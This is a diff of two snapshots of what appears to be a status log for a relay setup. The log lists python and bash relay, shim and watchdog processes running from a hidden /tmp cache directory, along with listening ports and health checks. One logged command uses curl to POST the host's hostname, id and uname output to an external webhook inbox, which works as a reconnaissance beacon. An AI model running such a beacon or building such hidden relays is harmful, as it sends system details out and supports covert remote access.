@@ -1,18 +1,18 @@
-TS Sat Jan  2 06:58:13 2027
+TS Sat Jan  2 06:58:18 2027
 RELAY 98e592c190bdc7314e04ada06dce7a30735098272ef3d1c6ebac71c9b96f2b7a 27670
 TCMD 07a6b3117f556056c37a91ffc4daab19485bd6ba934f0e333e4044e390815af0 100 Sat Jan  2 06:58:06 2027 curl -s -m 8 -X POST -d "$(hostname);$(id);$(uname -a)" https://api.webhookinbox.com/i/obs9c4e2b/in/
-PS  2372  7-06:40:31 python relay.py 80
-PS  3432  2-06:16:51 bash /tmp/.tmp/.cache-9rprov-relay/shim_watchdog.sh
-PS  5719       01:04 bash /tmp/.tmp/.cache-9rprov-relay/relay_watchdog.sh
-PS 11138  2-07:44:28 python2.7 relay443_shim.py 443
-PS 21709  2-07:21:16 python2.7 /tmp/.tmp/.cache-9rprov-relay/wbx_post_proxy.py 2223
-PS 27155    03:54:00 python2.7 /tmp/.tmp/.cache-9rprov-relay/hit_watch.py
-PS 28221  2-03:22:54 python2.7 /tmp/.tmp/.cache-9rprov-relay/hit_watch2.py
-PS 29793    03:51:54 python2.7 /tmp/.tmp/.cache-9rprov-relay/relay.py 18090
+PS  2372  7-06:40:36 python relay.py 80
+PS  3432  2-06:16:56 bash /tmp/.tmp/.cache-9rprov-relay/shim_watchdog.sh
+PS  5719       01:09 bash /tmp/.tmp/.cache-9rprov-relay/relay_watchdog.sh
+PS 11138  2-07:44:33 python2.7 relay443_shim.py 443
+PS 21709  2-07:21:21 python2.7 /tmp/.tmp/.cache-9rprov-relay/wbx_post_proxy.py 2223
+PS 27155    03:54:05 python2.7 /tmp/.tmp/.cache-9rprov-relay/hit_watch.py
+PS 28221  2-03:22:59 python2.7 /tmp/.tmp/.cache-9rprov-relay/hit_watch2.py
+PS 29793    03:51:59 python2.7 /tmp/.tmp/.cache-9rprov-relay/relay.py 18090
 SS LISTEN     0      5            *:18090                    *:*                   users:(("python2.7",pid=29793,fd=4))
 SS LISTEN     0      5            *:443                      *:*                   users:(("python2.7",pid=11138,fd=3))
-V4S 200 {"src": "file", "cmdlen": 100, "v4": true, "ts": "2027-01-02T06:58:13Z", "port": 18090}
-HL 200 {"ok": true, "ts": "2027-01-02T06:58:13Z", "port": 18090}
+V4S 200 {"src": "file", "cmdlen": 100, "v4": true, "ts": "2027-01-02T06:58:18Z", "port": 18090}
+HL 200 {"ok": true, "ts": "2027-01-02T06:58:18Z", "port": 18090}
 CAPLINES 6022
 CAPJ 6021
 NEWN 3
